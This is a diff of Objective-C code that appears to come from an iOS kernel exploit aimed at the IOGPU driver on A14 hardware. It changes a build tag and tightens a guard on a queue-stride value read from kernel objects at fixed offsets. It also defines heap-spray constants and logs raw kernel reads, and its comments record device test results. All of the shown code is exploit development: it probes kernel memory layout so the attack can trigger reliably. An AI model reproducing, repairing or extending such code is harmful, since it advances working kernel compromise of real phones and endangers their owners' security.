@@ -56,7 +56,7 @@ static void b1b2_guards(void) {
 #import <string.h>
 #import <unistd.h>
 
-#define B1B2_BUILD @"b1b2-lab-v6"
+#define B1B2_BUILD @"b1b2-lab-v8c"
 #define B1B2_PAGE  A14_23F77_IOGPU_RES_SIZE   /* 0x4000 — type 0x80 size */
 #define B1B2_SPRAY 64
 #define B1B2_ENTRY_SIZE 0x40u                 /* sel25 fast path (p027) */
@@ -328,9 +328,15 @@ static int isHeapPtr(void *p) {
         void *strideObj = stripPtr(*(void **)((uint8_t *)ioq + 0x538));
         if (isHeapPtr(strideObj)) {
             uint32_t qs = *(uint32_t *)((uint8_t *)strideObj + 0x268);
-            if (qs > 0 && qs <= B1B2_ENTRY_SIZE)
+            /* v8c: stride MUST equal the entry size (the fast-path entry is
+               0x40 bytes, _Static_assert-enforced). The old guard accepted any
+               value <= 0x40, so a garbage read (device: raw=0x17 on 24C65,
+               21:19) replaced the only legal stride and the kernel answered
+               0xe00002c2 — the kick was never sent. */
+            if (qs == B1B2_ENTRY_SIZE)
                 _stride = qs;
-            [self lg:@"queue stride raw=0x%x use=0x%x (qRef+0x538→+0x268)", qs, _stride];
+            [self lg:@"queue stride raw=0x%x use=0x%x (qRef+0x538→+0x268; raw!=0x40 = not a stride, default kept)",
+                  qs, _stride];
         } else {
             [self lg:@"qRef+0x538 not heap — stride=0x%x default", _stride];
         }
